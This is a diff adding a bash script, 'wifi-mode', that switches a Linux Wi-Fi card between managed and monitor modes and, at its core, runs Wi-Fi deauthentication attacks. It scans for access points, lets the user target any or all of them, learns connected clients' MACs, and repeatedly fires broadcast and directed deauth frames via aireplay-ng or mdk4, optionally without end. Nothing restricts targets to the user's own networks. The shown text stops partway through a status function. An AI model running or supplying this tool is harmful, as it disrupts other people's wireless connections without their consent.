@@ -1,0 +1,772 @@
+#!/usr/bin/env bash
+# wifi-mode — adapter mode switching, AP discovery, deauth. One card, no flags to memorize.
+#   wifi-mode              interactive menu
+#   wifi-mode status
+#   wifi-mode reset               force a clean managed state on a stuck card
+#   wifi-mode clean               delete runtime temp files + stray monitor vifs
+#   wifi-mode watch               capture deauth frames, to prove they go out
+#   wifi-mode diag                RX + injection check: does the radio really work
+#   wifi-mode mon [iface]
+#   wifi-mode managed [iface]
+#   wifi-mode scan [pattern]
+#   wifi-mode deauth              scan, pick targets, fire
+#   wifi-mode deauth -a BSSID -c CH [-n N]
+#   wifi-mode --dry-run <sub>     print the commands, touch nothing
+#
+# Single card = one role at a time. Deauthing clients needs the card in monitor
+# on the target AP's channel, so the card cannot also be serving/connected while
+# it injects. Elevates itself with sudo (status/clean-status excepted). Exits
+# clean: whatever mode you entered, the card goes back to managed + NetworkManager.
+#
+# Built against rtw89_8922ae (RTL8922AE). A retyped base is deaf there; a
+# monitor vif with the base down both receives and injects. Chips that refuse
+# the vif fall back to retyping the base.
+
+set -uo pipefail
+IFS=$'\n\t'
+
+PROG=${0##*/}
+CONF=/etc/wifi-mode.conf
+DRY=0
+IFACE=""
+ORIG_TYPE=""
+NM_CONN=""
+TOUCHED=0
+WL=/tmp/wifi-mode-bl.txt
+
+c_r=$'\e[31m'; c_g=$'\e[32m'; c_y=$'\e[33m'; c_b=$'\e[36m'; c_d=$'\e[2m'; c_0=$'\e[0m'
+[ -t 1 ] || { c_r=; c_g=; c_y=; c_b=; c_d=; c_0=; }
+exec 3>&2   # trace channel: survives redirects of the command's own output
+
+say()  { printf '%s[%s]%s %s\n' "$c_b" "$PROG" "$c_0" "$*"; }
+ok()   { printf '%s  ok%s %s\n' "$c_g" "$c_0" "$*"; }
+warn() { printf '%s  !%s  %s\n' "$c_y" "$c_0" "$*" >&2; }
+die()  { printf '%s  x%s  %s\n' "$c_r" "$c_0" "$*" >&2; exit 1; }
+step() { printf '%s >%s ' "$c_d" "$c_0" >&3; printf '%s ' "$@" >&3; printf '\n' >&3; }
+note() { printf '%s   .%s %s\n' "$c_d" "$c_0" "$*" >&3; }
+
+run() {
+  if (( DRY )); then printf '%s   + %s' "$c_d" "$c_0" >&3; printf '%q ' "$@" >&3; printf '\n' >&3; return 0; fi
+  step "$@"; "$@"
+}
+
+need_root() { (( DRY )) && return 0; [[ ${EUID} -eq 0 ]] || die "root required — rerun with sudo"; }
+
+have() { command -v "$1" >/dev/null 2>&1; }
+
+# ---------- interface ----------
+
+detect_iface() {
+  local i
+  if [[ -f $CONF ]]; then
+    i=$(awk -F= '/^iface=/{print $2; exit}' "$CONF")
+    [[ -n ${i:-} && -d /sys/class/net/$i ]] && { echo "$i"; return; }
+  fi
+  for i in /sys/class/net/*; do
+    i=${i##*/}
+    [[ $i == lo ]] && continue
+    [[ -e /sys/class/net/$i/wireless ]] || continue
+    echo "$i"; return
+  done
+  die "no wireless interface found — pass one explicitly"
+}
+
+resolve_iface() {
+  IFACE=${1:-}
+  [[ -n $IFACE ]] || IFACE=$(detect_iface)
+  [[ -d /sys/class/net/$IFACE ]] || die "no such interface: $IFACE"
+  [[ -e /sys/class/net/$IFACE/wireless || -d /sys/class/net/$IFACE/phy80211 ]] \
+    || die "$IFACE is not wireless"
+  [[ -n $(iw dev "$IFACE" info 2>/dev/null) ]] \
+    || die "$IFACE has no phy — driver not loaded?"
+}
+
+cur_type() { iw dev "$IFACE" info 2>/dev/null | awk '/^[[:space:]]*type /{print $2}'; }
+chan_now() { iw dev "$IFACE" info 2>/dev/null | awk '/channel/{print $2; exit}'; }
+phy_of()   { cat "/sys/class/net/$1/phy80211/name" 2>/dev/null; }
+
+# Can this phy run monitor *alongside* another interface? rtw89/RTL8922AE: no.
+# True only if "monitor" appears inside a "valid interface combinations" block.
+monitor_concurrent() {
+  local phy; phy=$(phy_of "${1:-$IFACE}") || return 1
+  [[ -n $phy ]] || return 1
+  iw phy "$phy" info 2>/dev/null | awk '
+    /valid interface combinations/{f=1; next}
+    f && /^[^ \t]/{f=0}
+    f && /monitor/{found=1}
+    END{ exit(found?0:1) }'
+}
+
+maybe_elevate() {  # re-run the whole thing under sudo once, preserving args
+  (( DRY )) && return 0
+  [[ ${EUID} -eq 0 ]] && return 0
+  if [[ ${WIFI_MODE_ELEVATED:-} == 1 ]]; then warn "still not root after sudo"; return 0; fi
+  have sudo || die "root required and sudo is not installed"
+  local self; self=$(readlink -f -- "$0")
+  say "elevating (password prompt follows)"
+  exec sudo -p "[wifi-mode] password: " -- env WIFI_MODE_ELEVATED=1 "$self" "$@"
+}
+
+is_monitor() { [[ $(cur_type) == monitor ]]; }
+
+nm_present() { [[ -d /run/NetworkManager ]] && have nmcli; }
+
+nm_managed_state() { nmcli -t -f GENERAL.STATE device show "$IFACE" 2>/dev/null | cut -d: -f2; }
+
+nm_is_managed() { nmcli -t -f GENERAL.NM-MANAGED device show "$IFACE" 2>/dev/null | cut -d: -f2; }
+
+nm_set_managed() {  # yes|no
+  nm_present || return 0
+  run nmcli device set "$IFACE" managed "$1" >/dev/null 2>&1 \
+    && ok "NetworkManager: managed=$1" \
+    || warn "NetworkManager: managed=$1 failed"
+}
+
+# ---------- state ----------
+
+snapshot() {
+  (( TOUCHED )) && return
+  ORIG_TYPE=$(cur_type)
+  NM_CONN=$(nmcli -t -f GENERAL.CONNECTION device show "$IFACE" 2>/dev/null | cut -d: -f2)
+  TOUCHED=1
+}
+
+cleanup() {
+  local rc=$?
+  trap '' INT TERM     # a second ^C must not abort the restore
+  if (( TOUCHED && !DRY )); then
+    printf '\n'
+    say "restoring ${IFACE} (was: ${ORIG_TYPE:-unknown})"
+    if [[ $IFACE == *mon && -d /sys/class/net/${IFACE%mon} ]]; then
+      iw dev "$IFACE" del 2>/dev/null; IFACE=${IFACE%mon}
+    fi
+    local want=${ORIG_TYPE:-managed}
+    case $want in managed|AP|ad-hoc|mesh|P2P-client|P2P-GO) ;; *) want=managed ;; esac
+    if [[ $(cur_type) != "$want" ]]; then
+      ip link set "$IFACE" down 2>/dev/null
+      iw dev "$IFACE" set type "$want" 2>/dev/null || iw dev "$IFACE" set type managed 2>/dev/null
+    fi
+    # base MUST be up before NetworkManager can reconnect (a down device fails silently)
+    ip link set "$IFACE" up 2>/dev/null
+    rfkill unblock wifi 2>/dev/null
+    nm_set_managed yes
+    if nm_present; then
+      nmcli radio wifi on >/dev/null 2>&1
+      [[ -n ${NM_CONN:-} && ${NM_CONN:-} != -- ]] \
+        && nmcli connection up "$NM_CONN" >/dev/null 2>&1 \
+        || nmcli device connect "$IFACE" >/dev/null 2>&1
+      # verify; retry once if NM left the device down
+      if [[ $(cat "/sys/class/net/$IFACE/operstate" 2>/dev/null) == down ]]; then
+        ip link set "$IFACE" up 2>/dev/null
+        [[ -n ${NM_CONN:-} && ${NM_CONN:-} != -- ]] && nmcli connection up "$NM_CONN" >/dev/null 2>&1
+      fi
+    fi
+    rm -f "$WL" "$WL.out"
+    ok "${IFACE} back to $(cur_type) — NM: $(nmcli -t -g GENERAL.CONNECTION device show "$IFACE" 2>/dev/null || echo n/a)"
+  fi
+  exit $rc
+}
+trap cleanup EXIT INT TERM
+
+# ---------- mode ----------
+
+# delete monitor/other vifs that share this phy but aren't the base name
+purge_stray_vifs() {  # $1 = base iface name
+  local base=$1 v
+  for v in /sys/class/net/*; do
+    v=${v##*/}
+    [[ $v == "$base" || $v == lo ]] && continue
+    [[ $v == "$base"* ]] || continue
+    [[ -e /sys/class/net/$v/phy80211 || -e /sys/class/net/$v/wireless ]] || continue
+    run iw dev "$v" del 2>/dev/null && ok "removed stale vif $v"
+  done
+}
+
+do_monitor() {
+  # rtw89: retyping the base to monitor gives a deaf iface. A monitor vif
+  # (wlo1mon, base down) both receives and injects, so build that.
+  need_root; resolve_iface "${1:-}"
+  local base vif phy
+  base=${IFACE%mon}
+  vif=${base}mon
+  [[ $IFACE == "$vif" ]] && is_monitor && { ok "$IFACE already a monitor vif"; return; }
+  snapshot
+  say "switching $base -> monitor vif $vif"
+  purge_stray_vifs "$base"
+  # free every interface slot: disconnect the managed role, deletes stale vifs above
+  nm_present && { run nmcli device set "$base" managed no >/dev/null 2>&1; run nmcli device disconnect "$base" >/dev/null 2>&1; }
+  rfkill unblock wifi 2>/dev/null || warn "rfkill unavailable"
+  # base must be DOWN for both interface-add and channel control on this driver
+  run ip link set "$base" down 2>/dev/null
+  if (( !DRY )); then
+    local made_vif=0
+    if iw dev "$base" interface add "$vif" type monitor >/dev/null 2>&1; then
+      made_vif=1
+    else
+      phy=$(phy_of "$base")
+      iw phy "${phy:-phy0}" interface add "$vif" type monitor >/dev/null 2>&1 && made_vif=1
+    fi
+    if (( !made_vif )); then
+      # Some phys refuse a vif but accept a base retype; rtw89 never hits this.
+      note "this phy refuses a monitor vif — retyping $base instead"
+      iw dev "$base" set type monitor >/dev/null 2>&1 \
+        || die "driver refused both a monitor vif and a base retype — not monitor-capable"
+      IFACE=$base
+    else
+      IFACE=$vif
+    fi
+    run ip link set "$IFACE" up || die "could not bring $IFACE up"
+  else
+    IFACE=$vif
+  fi
+  (( DRY )) && return 0
+  sleep 0.4
+  is_monitor || die "driver did not place $IFACE in monitor mode"
+  ok "$IFACE is a $c_b$(cur_type)$c_0 on ch $(chan_now) — ready"
+  [[ $IFACE == *mon && $IFACE != "$base" ]] \
+    && note "base $base stays down while the vif injects (single-role phy)"
+  say "deauth: $PROG deauth   |   watch: $PROG watch   |   restore: $PROG managed"
+}
+
+rx_ok() {  # any frame on the tuned channel in 3s
+  timeout 3 tcpdump -i "$IFACE" -n -c 1 >/dev/null 2>&1
+}
+
+do_managed() {
+  need_root; resolve_iface "${1:-}"
+  snapshot
+  local base=${IFACE%mon}
+  if [[ $IFACE == *mon && $IFACE != "$base" ]]; then
+    say "removing monitor vif $IFACE"; run iw dev "$IFACE" del; IFACE=$base
+  fi
+  if is_monitor; then
+    say "retyping $IFACE to managed"
+    run ip link set "$IFACE" down || die "could not bring $IFACE down"
+    run iw dev "$IFACE" set type managed || die "driver refused managed mode"
+    run ip link set "$IFACE" up
+  else
+    run ip link set "$IFACE" up 2>/dev/null   # base was left down for the monitor vif
+  fi
+  rfkill unblock wifi 2>/dev/null
+  if nm_present; then
+    run nmcli radio wifi on >/dev/null 2>&1
+    nm_set_managed yes
+    run nmcli device connect "$IFACE" >/dev/null || warn "NM did not auto-connect"
+  fi
+  ok "$IFACE is managed"
+  TOUCHED=0
+}
+
+do_reset() {  # force a clean managed state, whatever an earlier run left behind
+  need_root; resolve_iface "${1:-}"
+  local base=${IFACE%mon}
+  say "resetting $base — removing stray vifs, forcing managed"
+  purge_stray_vifs "$base"
+  run ip link set "$base" down 2>/dev/null
+  run iw dev "$base" set type managed 2>/dev/null || warn "driver refused managed mode"
+  run ip link set "$base" up 2>/dev/null
+  rfkill unblock wifi 2>/dev/null
+  if nm_present; then
+    run nmcli radio wifi on >/dev/null 2>&1
+    nm_set_managed yes
+    run nmcli device connect "$base" >/dev/null 2>&1 || warn "NM did not reconnect"
+  fi
+  ok "$base reset to $(cur_type)"
+  TOUCHED=0
+}
+
+do_clean() {  # delete runtime temp files + any stray monitor vif
+  local f removed=0
+  say "cleaning wifi-mode leftovers"
+  shopt -s nullglob
+  for f in /tmp/wifi-mode.* /tmp/wifi-mode-last-scan /tmp/wifi-mode-bl.txt /tmp/wifi-mode-bl.txt.out; do
+    [[ -e $f ]] || continue
+    if rm -f "$f" 2>/dev/null; then ok "removed $f"; removed=$((removed+1)); else warn "could not remove $f (root-owned? rerun with sudo)"; fi
+  done
+  shopt -u nullglob
+  if IFACE=$(detect_iface 2>/dev/null) && [[ -n ${IFACE:-} ]]; then
+    local base=${IFACE%mon} v
+    for v in /sys/class/net/*; do
+      v=${v##*/}
+      [[ $v == "$base" || $v == lo ]] && continue
+      [[ $v == "$base"* ]] || continue
+      [[ -e /sys/class/net/$v/phy80211 || -e /sys/class/net/$v/wireless ]] || continue
+      if iw dev "$v" del 2>/dev/null; then ok "removed stray vif $v"; removed=$((removed+1)); fi
+    done
+  fi
+  say "removed $removed item(s)"
+}
+
+ensure_managed() {
+  is_monitor && do_managed "$IFACE"
+  ip link set "$IFACE" up 2>/dev/null
+  [[ $(nm_is_managed) == yes ]] || nm_set_managed yes
+  rfkill unblock wifi 2>/dev/null
+}
+
+# ---------- scan ----------
+
+chan_of() {
+  awk -v f="$1" 'BEGIN{
+    if (f>=2407&&f<=2472) c=int((f-2407)/5)+1
+    else if (f>=5180&&f<=5825) c=int((f-5180)/5)+1
+    else if (f>=5955) c=int((f-5955)/5)+1
+    else c=0
+    printf "%d", c }'
+}
+
+band_of() { awk -v f="$1" 'BEGIN{ if(f<2500) print "2.4"; else if(f<5950) print "5"; else print "6" }'; }
+
+wait_up() {  # give the driver a moment to leave "down" after a retype
+  local i s
+  for i in 1 2 3 4 5 6 7 8; do
+    s=$(cat "/sys/class/net/$IFACE/operstate" 2>/dev/null)
+    [[ $s == down ]] || return 0
+    sleep 0.5
+  done
+}
+
+parse_iw() {  # $1 = iw scan dump, $2 = pattern
+  awk -v pat="$2" '
+    function flush(){ if(bss!="") printf "%s\t%.1f\t%d\t%s\t%s\n", sig, freq, chan(freq), bss, (ssid==""?"<hidden>":ssid) }
+    function chan(f){ if(f>=2407&&f<=2472) return int((f-2407)/5)+1; if(f>=5180&&f<=5825) return int((f-5180)/5)+1; if(f>=5955) return int((f-5955)/5)+1; return 0 }
+    /^BSS /{ flush(); bss=$2; sub(/\(.*/,"",bss); ssid=""; freq=0; sig=-100; next }
+    /^[ \t]*freq:/{ freq=$2+0 }
+    /^[ \t]*signal:/{ sig=$2+0 }
+    /^[ \t]*SSID:/{ sub(/^[ \t]*SSID:[ \t]*/,""); ssid=$0 }
+    END{ flush() }' "$1" \
+    | { if [[ -n $2 ]]; then grep -i -- "$2"; else cat; fi; } \
+    | sort -t$'\t' -k1,1nr \
+    | awk -F'\t' '!seen[$4]++'
+}
+
+parse_nmcli() {  # same shape, from NetworkManager, for cards that refuse iw scan
+  nmcli -t -f SSID,BSSID,CHAN,FREQ,SIGNAL device wifi list 2>/dev/null \
+    | sed 's/\\:/@@/g' \
+    | awk -F: -v pat="$1" '
+        { b=$2; gsub(/@@/,":",b); ss=$1; gsub(/@@/,":",ss)
+          f=$4; sub(/[^0-9].*/,"",f); f+=0
+          if (pat!="" && tolower(ss) !~ tolower(pat)) next
+          if (b in seen) next; seen[b]=1
+          printf "%s\t%d\t%d\t%s\t%s\n", ($5/2)-100, f, $3+0, b, (ss==""?"<hidden>":ss) }' \
+    | sort -t$'\t' -k1,1nr
+}
+
+scan() {  # $1 = pattern
+  local pat=${1:-} raw RAW ERR CACHE=/tmp/wifi-mode-last-scan scanned=0
+  need_root; resolve_iface
+  ensure_managed
+  say "scanning on $IFACE${pat:+ (filter: $pat)}"
+
+  RAW=$(tmpfile); ERR=$(tmpfile)
+  if (( DRY )) && [[ ${EUID} -ne 0 ]]; then
+    if [[ -s $CACHE && -r $CACHE ]]; then
+      say "dry-run without root: reusing cached scan"
+      rm -f "$RAW"; RAW=$CACHE; scanned=1
+    else
+      say "no cached scan — reading NetworkManager's own list"
+      raw=$(parse_nmcli "$pat")
+    fi
+  else
+    wait_up
+    if run iw dev "$IFACE" scan >"$RAW" 2>"$ERR"; then
+      scanned=1
+    else
+      warn "active scan failed — $(_first "$ERR")"
+      warn "waiting for $IFACE to settle, then one retry"; sleep 1.5
+      run iw dev "$IFACE" scan >"$RAW" 2>"$ERR" && scanned=1
+    fi
+    if (( !scanned )); then
+      warn "iw scan failed — $(_first "$ERR")"
+      warn "falling back to NetworkManager scan"
+      run nmcli device wifi rescan >/dev/null 2>&1; sleep 1.5
+      raw=$(parse_nmcli "$pat")
+    fi
+  fi
+  if (( scanned )); then
+    raw=$(parse_iw "$RAW" "$pat")
+    [[ $RAW == "$CACHE" ]] || { cp "$RAW" "$CACHE" 2>/dev/null && chmod 644 "$CACHE" 2>/dev/null; } || true
+    if [[ -z $raw && -n $pat && $RAW != "$CACHE" ]]; then
+      note "no '$pat' in that pass — rescanning once"
+      run iw dev "$IFACE" scan >"$RAW" 2>"$ERR" && raw=$(parse_iw "$RAW" "$pat")
+    fi
+  fi
+
+  [[ $RAW == "$CACHE" ]] || rm -f "$RAW"
+  rm -f "$ERR"
+  [[ -n $raw ]] || {
+    warn "nothing matched"
+    if [[ $(nm_is_managed) != yes ]]; then
+      warn "NetworkManager has $IFACE unmanaged — that's why the list is empty"
+      warn "run for real, or '$PROG reset' to force a clean managed state"
+    fi
+    return 1
+  }
+  SCAN_RESULTS=$(printf '%s\n' "$raw")
+  SCAN_COUNT=$(printf '%s\n' "$raw" | wc -l)
+
+  printf '\n%s #  SIGNAL  CH  BAND  BSSID              SSID%s\n' "$c_d" "$c_0"
+  printf '%s\n' "$raw" | awk -F'\t' '{
+    n++; band=($2<2500?"2.4":($2<5950?"5":"6"))
+    printf "%-3d %6.1f  %-3d %-4s %-18s %s\n", n, $1, $3, band, $4, $5 }'
+  printf '\n%s%d APs%s\n' "$c_d" "$SCAN_COUNT" "$c_0"
+}
+
+_first() {  # first real message from a log, skipping our own command trace
+  [[ -f $1 ]] || { echo "unknown error"; return; }
+  sed 's/\x1b\[[0-9;]*m//g' "$1" | awk '!/^[[:space:]]*[>+]/{print; exit}'
+}
+
+tmpfile() {
+  mktemp -t wifi-mode.XXXXXX 2>/dev/null \
+    || mktemp "${TMPDIR:-/tmp}/wifi-mode.XXXXXX" 2>/dev/null \
+    || { local d=${XDG_CACHE_HOME:-$HOME/.cache}/wifi-mode; mkdir -p "$d" && mktemp "$d/wifi-mode.XXXXXX"; } \
+    || die "cannot create a temp file"
+}
+
+discover_clients() {  # $1 = BSSID; echo unicast client MACs seen talking to it
+  local bssid=$1 f
+  f=$(tmpfile)
+  timeout 5 tcpdump -i "$IFACE" -w "$f" -c 600 \
+    'type data or (type mgt and (subtype assoc-req or subtype reassoc-req or subtype auth))' \
+    >/dev/null 2>&1
+  python3 - "$f" "$bssid" <<'PY' 2>/dev/null
+import sys
+from scapy.all import rdpcap, Dot11
+f, bssid = sys.argv[1], sys.argv[2].lower()
+cl = set()
+try:
+    for p in rdpcap(f):
+        if not p.haslayer(Dot11):
+            continue
+        d = p[Dot11]
+        a = [x.lower() for x in (d.addr1, d.addr2, d.addr3) if x]
+        if bssid in a:
+            for x in a:
+                if x != bssid and x != "ff:ff:ff:ff:ff:ff" and not (int(x.split(":")[0], 16) & 1):
+                    cl.add(x)
+except Exception:
+    pass
+print(" ".join(sorted(cl)))
+PY
+  rm -f "$f"
+}
+
+# ---------- deauth ----------
+
+pick_targets() {
+  scan "${1:-}" || die "no targets"
+  local sel
+  printf '\n%sselect%s [all, 1, 3,5-7] > ' "$c_d" "$c_0"
+  read -r sel || die "aborted"
+  [[ $sel == all || $sel == a ]] && { SEL=$(printf '%s\n' "$SCAN_RESULTS"); return; }
+  SEL=$(printf '%s\n' "$SCAN_RESULTS" | awk -F'\t' -v want="$sel" '
+    BEGIN{ gsub(/[[:space:]]/,"",want); n=split(want,parts,","); for(i=1;i<=n;i++){ if(parts[i]~/-/){split(parts[i],r,"-"); for(x=r[1];x<=r[2];x++) w[x]=1} else w[parts[i]]=1 } }
+    { if (++c in w) print }')
+  [[ -n $SEL ]] || die "nothing selected"
+}
+
+tune() {  # $1 = channel, $2 = quiet; returns 1 if the radio won't go there
+  local ch=$1 quiet=${2:-} got
+  run iw dev "$IFACE" set channel "$ch" >/dev/null 2>&1
+  got=$(chan_now)
+  if [[ $got != "$ch" ]]; then
+    # rtw89 and friends only accept a channel while the interface is down
+    run ip link set "$IFACE" down 2>/dev/null
+    run iw dev "$IFACE" set channel "$ch" >/dev/null 2>&1
+    have iwconfig && run iwconfig "$IFACE" channel "$ch" >/dev/null 2>&1
+    run ip link set "$IFACE" up 2>/dev/null
+    got=$(chan_now)
+  fi
+  if [[ $got == "$ch" ]]; then
+    [[ -n $quiet ]] || ok "$IFACE tuned to ch $ch"
+    return 0
+  fi
+  [[ -n $quiet ]] || warn "could not tune $IFACE to ch $ch — card reports '${got:-no channel}'"
+  return 1
+}
+
+probe_rx() {  # $1 = channel: tune there AND confirm the radio hears that channel
+  tune "$1" quiet || return 1
+  sleep 0.5
+  rx_ok
+}
+
+attack_mode() {  # $1 = channel; guarantee a monitor iface tuned to that channel
+  local ch=${1:-}
+  [[ -n $ch ]] || die "no channel for the attack"
+  # dry-run never builds a real vif, so there is nothing to tune — print intent only
+  (( DRY )) && { note "would build monitor vif and tune to ch $ch"; return 0; }
+  is_monitor || do_monitor
+  tune "$ch" || die "cannot get $IFACE onto ch $ch — try '$PROG reset', then retry"
+  note "injecting on $IFACE (ch $ch)"
+}
+
+fire() {  # $1=count $2=bssid $3=client(opt) — aireplay emits; broadcast when no client
+  local args=(aireplay-ng -D --ignore-negative-one --deauth "$1" -a "$2") out rc
+  [[ -n ${3:-} ]] && args+=(-c "$3")
+  if (( DRY )); then printf '%s   + ' "$c_d" >&3; printf '%q ' "${args[@]}" "$IFACE" >&3; printf '\n' >&3; return 0; fi
+  out=$(tmpfile)
+  "${args[@]}" "$IFACE" >"$out" 2>&1; rc=$?
+  case $rc in 0|130|143) ;; *) warn "aireplay-ng exit $rc ($2 $([[ -n ${3:-} ]] && echo "-> $3" || echo broadcast)): $(_first "$out")" ;; esac
+  rm -f "$out"
+}
+
+do_deauth() {
+  local attacks=0 chan="" bssid="" count=0 engine="" desc n_t mflag=0
+  while getopts ':a:c:n:m' o; do
+    case $o in
+      a) bssid=$OPTARG ;;
+      c) chan=$OPTARG ;;
+      n) count=$OPTARG ;;
+      m) mflag=1 ;;
+      *) die "bad flag -$OPTARG" ;;
+    esac
+  done
+  shift $((OPTIND-1))
+  count=${count:-0}
+  [[ $count =~ ^[0-9]+$ ]] || die "-n wants a packet count (0 = endless)"
+  need_root; resolve_iface "${1:-}"
+
+  if [[ -n $bssid ]]; then
+    [[ -n $chan ]] || die "-c CHANNEL required with -a (or use bare 'deauth' to pick from a scan)"
+    SEL=$'-100\t0\t'"$chan"$'\t'"$bssid"$'\tmanual'
+  else
+    pick_targets "${@:2}"
+    chan=$(printf '%s\n' "$SEL" | head -1 | cut -f3)
+    [[ $(printf '%s\n' "$SEL" | wc -l) -eq 1 ]] || note "multiple APs — targets are cycled"
+  fi
+
+  printf '\n%s--- targets ---%s\n' "$c_b" "$c_0"
+  printf '%s\n' "$SEL" | while IFS=$'\t' read -r s fr ch b ss; do printf '  %s  ch%-3s %s\n' "$b" "$ch" "${ss:-}"; done
+
+  # aireplay-ng actually radiates here (scapy sendp tx = 0). -m keeps mdk4.
+  if (( mflag )); then engine=mdk4
+  elif have aireplay-ng; then engine=aireplay
+  elif have mdk4; then engine=mdk4
+  else die "aireplay-ng (or mdk4) required to inject"; fi
+  case $engine in
+    aireplay) desc="aireplay-ng — directed + broadcast deauth, client discovery" ;;
+    mdk4)     desc="mdk4 (traffic-based; sends nothing to an idle AP)" ;;
+  esac
+  printf '\n%sattack:%s %s   rounds: %s\n' "$c_d" "$c_0" "$desc" \
+    "$([[ $count -gt 0 ]] && echo "$count" || echo "endless")"
+  printf '%sCtrl-C to stop (card auto-restores). For a live kick, connect a device to the target.%s\n\n' "$c_y" "$c_0"
+  read -r -p "start? [Y/n] " go || go=y
+  [[ $go == n* ]] && { say "cancelled"; exit 0; }
+
+  snapshot
+  is_monitor || do_monitor        # builds the wlo1mon vif (the path that actually works)
+  attack_mode "$chan"             # tunes the vif to the target channel
+  n_t=$(printf '%s\n' "$SEL" | wc -l)
+  note "a deauth only DROPS a client that is actually connected; broadcast alone"
+  note "connect a device to the target so its MAC is learned, then it gets kicked"
+  note "phones rejoin in ~1s — expect a blip, not a lasting outage"
+
+  if [[ $engine == mdk4 ]]; then
+    tune "$chan"
+    if (( n_t == 1 )); then
+      run mdk4 "$IFACE" d -B "$(printf '%s\n' "$SEL" | head -1 | cut -f4)" -c "$chan"
+    else
+      printf '%s\n' "$SEL" | cut -f4 >"$WL"
+      run mdk4 "$IFACE" d -b "$WL" -c "$chan"
+    fi
+    return
+  fi
+
+  # ---- aireplay engine: learn clients, then broadcast + directed every round ----
+  local burst=16 round=0 ncl
+  local -A CLIENTS=()
+  while IFS=$'\t' read -r s fr ch b ss; do
+    tune "$ch" quiet || { warn "cannot tune to ch $ch for $b — skipping"; continue; }
+    CLIENTS[$b]=$(discover_clients "$b")
+    ncl=$(wc -w <<<"${CLIENTS[$b]:-}")
+    note "$b (ch$ch) learned $ncl client(s) -> $([[ $ncl -gt 0 ]] && echo 'directed+broadcast' || echo 'broadcast only')"
+  done <<<"$SEL"
+
+  while :; do
+    round=$((round+1))
+    while IFS=$'\t' read -r s fr ch b ss; do
+      tune "$ch" quiet || continue
+      ncl=$(wc -w <<<"${CLIENTS[$b]:-}")
+      fire "$burst" "$b"                       # broadcast deauth
+      # global IFS has no space, so split the MAC list ourselves before firing
+      local -a clist=()
+      IFS=' ' read -r -a clist <<<"${CLIENTS[$b]:-}"
+      for c in "${clist[@]}"; do
+        [[ -n $c ]] && fire "$burst" "$b" "$c"
+      done
+      printf '%s> round %-3d %s ch%-2s clients=%d %s%s\n' \
+        "$c_d" "$round" "$b" "$ch" "$ncl" \
+        "$([[ $ncl -gt 0 ]] && echo 'directed+broadcast' || echo 'broadcast only')" "$c_0" >&3
+    done <<<"$SEL"
+    if (( round % 20 == 0 )); then          # re-learn clients that joined mid-run
+      while IFS=$'\t' read -r s fr ch b ss; do
+        tune "$ch" quiet || continue
+        CLIENTS[$b]=$(discover_clients "$b")
+      done <<<"$SEL"
+    fi
+    [[ $count -gt 0 && $round -ge $count ]] && break
+    sleep 0.15
+  done
+}
+
+do_diag() {
+  need_root; resolve_iface "${1:-}"
+  local drv n ch sr
+  # pick a busy channel while still managed, so --test has real APs to answer
+  if [[ $(cur_type) != monitor ]]; then
+    ensure_managed
+    sr=$(iw dev "$IFACE" scan 2>/dev/null)
+    ch=$(printf '%s\n' "$sr" | awk '
+      /^BSS /{c=0; s=""}
+      /\* channel /{c=$3}
+      /signal:/{s=$2}
+      { if (c>0 && s!="") { v=s+0; if (v>best[c]) best[c]=v } }
+      END{ for (k in best) if (best[k]>mb) {mb=best[k]; mc=k} if (mc=="") mc="6"; print mc }')
+    note "switching to monitor (vif) for the test"
+    do_monitor
+  fi
+  [[ -n ${ch:-} ]] && tune "$ch" quiet
+  run ip link set "$IFACE" up 2>/dev/null
+  drv=$(readlink -f "/sys/class/net/$IFACE/device/driver" 2>/dev/null); drv=${drv##*/}
+  say "diag: $IFACE"
+  printf '  driver  %s\n  type    %s\n  channel %s\n  rfkill  %s\n' \
+    "${drv:-unknown}" "$(cur_type)" "$(chan_now)" \
+    "$(rfkill list wifi 2>/dev/null | awk '/Soft/{print $3; exit}')"
+  [[ $(cur_type) == monitor ]] || { warn "not in monitor mode"; return 1; }
+  n=$(timeout 4 tcpdump -i "$IFACE" -n 'type mgt subtype beacon' 2>/dev/null | wc -l)
+  printf '  rx      %s beacon(s) in 4s on ch %s\n' "${n:-0}" "$(chan_now)"
+  [[ ${n:-0} -lt 1 ]] && warn "no beacons heard — channel may be empty; injection test still runs"
+  printf '  inject  aireplay-ng --test (real APs must ANSWER our injected probes)\n'
+  local out ok_inj=0 fa
+  out=$(tmpfile)
+  timeout 22 aireplay-ng --test "$IFACE" >"$out" 2>&1
+  if grep -qi 'Injection is working' "$out"; then ok_inj=1
+  elif grep -qE '[0-9]+/[0-9]+:' "$out" && ! grep -qi 'No Answer' "$out"; then ok_inj=1; fi
+  if (( ok_inj )); then
+    ok "injection is working — APs answered injected frames on ch $(chan_now)"
+  else
+    fa=$(grep -oE 'Found [0-9]+ APs' "$out" | tail -1)
+    warn "injection not confirmed${fa:+ (${fa})} — tune to a busy channel and retry ('$PROG deauth')"
+    rm -f "$out"; return 1
+  fi
+  rm -f "$out"
+  ok "radio transmits — directed deauth will reach a connected client"
+}
+
+do_watch() {  # $1 = pcap path or iface, $2 = iface
+  local pcap=""
+  need_root
+  if [[ -n ${1:-} && -d /sys/class/net/$1 ]]; then resolve_iface "$1"
+  else pcap=${1:-}; resolve_iface "${2:-}"; fi
+  have tcpdump || die "tcpdump not installed"
+  [[ $(cur_type) == monitor ]] || { note "not in monitor — switching for the capture"; do_monitor; }
+  run ip link set "$IFACE" up 2>/dev/null
+  local filt='type mgt and (subtype deauth or subtype disassoc or subtype auth or subtype assoc-req or subtype reassoc-req)'
+  say "watching $IFACE — deauth out, client auth/assoc back (Ctrl-C to stop)"
+  note "SA == your radio and DA == ff:ff:ff:ff:ff:ff means a broadcast deauth left the card"
+  note "an auth/assoc from a client MAC right after means the client was actually kicked"
+  if [[ -n $pcap ]]; then
+    run tcpdump -i "$IFACE" -n -e -w "$pcap" "$filt"; say "saved $pcap"
+  else
+    run tcpdump -i "$IFACE" -n -l -e "$filt"
+  fi
+}
+
+do_status() {
+  resolve_iface "${1:-}"
+  local phy; phy=$(cat "/sys/class/net/$IFACE/phy80211/name" 2>/dev/null || echo "-")
+  printf '%s adapter %s%s\n' "$c_b" "$IFACE" "$c_0"
+  printf '  type    %s\n' "$(cur_type)"
+  local ch; ch=$(iw dev "$IFACE" info | awk '/channel/{print $2" "$3" "$4}' | tr -d ',')
+  printf '  channel %s\n' "${ch:-—}"
+  printf '  txpower %s\n' "$(iw dev "$IFACE" info | awk '/txpower/{print $2" "$3}')"
+  printf '  phy     %s\n' "$phy"
+  printf '  NM      %s\n' "$(nm_managed_state 2>/dev/null || echo n/a)"
+  local rk; rk=$(rfkill list wifi 2>/dev/null | awk '/Soft/{print $3; exit}')
